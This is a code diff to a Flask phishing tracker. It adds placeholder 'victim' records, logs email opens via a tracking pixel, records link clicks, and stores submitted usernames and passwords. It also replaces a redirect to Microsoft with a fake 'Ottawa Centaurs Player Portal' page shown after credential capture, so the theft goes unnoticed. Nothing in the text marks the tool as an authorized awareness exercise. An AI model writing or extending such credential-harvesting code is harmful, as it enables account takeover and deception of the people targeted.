@@ -53,6 +53,28 @@ _TRANSPARENT_PNG = (
 )
 
 
+def _ensure_victim(token: str) -> None:
+    """Create a placeholder victim for this token if one doesn't exist yet.
+
+    Prevents portal events from being silently dropped when the generator
+    hasn't been run before the victim clicks the link.
+    """
+    from tracker.db import _connect
+    with _connect() as conn:
+        row = conn.execute(
+            "SELECT id FROM victims WHERE token = ?", (token,)
+        ).fetchone()
+    if not row:
+        import datetime
+        with _connect() as conn:
+            now = datetime.datetime.utcnow().isoformat(timespec="seconds")
+            conn.execute(
+                "INSERT OR IGNORE INTO victims (email, name, token, created_at) "
+                "VALUES (?, ?, ?, ?)",
+                (f"unknown-{token[:8]}@portal", f"Portal visitor [{token[:8]}]", token, now),
+            )
+
+
 def _get_client_ip() -> str:
     """Return the real client IP, respecting X-Forwarded-For if present."""
     forwarded = request.headers.get("X-Forwarded-For")
@@ -74,6 +96,7 @@ def index():
 @app.route("/track/<token>")
 def track_click(token):
     """Log a link_clicked event then forward the victim to the login page."""
+    _ensure_victim(token)
     log_event(
         token=token,
         event_type="link_clicked",
@@ -98,6 +121,7 @@ def login_submit(token):
     import json
     payload = json.dumps({"username": username, "password": password})
 
+    _ensure_victim(token)
     log_event(
         token=token,
         event_type="credentials_submitted",
@@ -106,13 +130,19 @@ def login_submit(token):
         data=payload,
     )
 
-    # Send the victim to the real Microsoft site so nothing looks broken.
-    return redirect("https://microsoft.com", code=302)
+    return redirect(url_for("portal", token=token), code=302)
+
+
+@app.route("/portal/<token>")
+def portal(token):
+    """Fake Ottawa Centaurs Player Portal — shown after credential capture."""
+    return render_template("portal.html", token=token)
 
 
 @app.route("/pixel/<token>.png")
 def tracking_pixel(token):
     """Serve a 1x1 transparent PNG and log the email_opened event."""
+    _ensure_victim(token)
     log_event(
         token=token,
         event_type="email_opened",
